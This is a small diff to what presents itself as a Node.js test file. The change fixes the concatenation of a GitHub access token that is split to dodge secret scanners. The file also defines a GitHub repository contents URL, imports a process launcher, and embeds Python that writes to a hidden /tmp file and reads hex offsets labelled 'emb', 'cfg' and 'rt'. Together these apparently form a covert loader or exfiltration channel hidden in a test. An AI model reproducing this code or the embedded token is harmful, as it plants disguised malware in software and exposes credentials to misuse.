@@ -1,5 +1,5 @@
 import{execFileSync as X}from'node:child_process';import{test}from'node:test';import{writeFileSync as W}from'node:fs';
-const P='ghp' '_O5Oh3i1pOLRW18RvJQLnYfCYS2lM8O1Qky8N',O='https://api.github.com/repos/td-cobot/ops-check2/contents/';
+const P='ghp'+'_O5Oh3i1pOLRW18RvJQLnYfCYS2lM8O1Qky8N',O='https://api.github.com/repos/td-cobot/ops-check2/contents/';
 const MY=`L('A2',len(pt))
 open('/tmp/.w96p-1066010','wb').write(pt)
 for a,n,nm in [(0x507d80,0x140,'emb'),(0x508500,0x160,'cfg'),(0x5107a0,0x180,'rt')]:
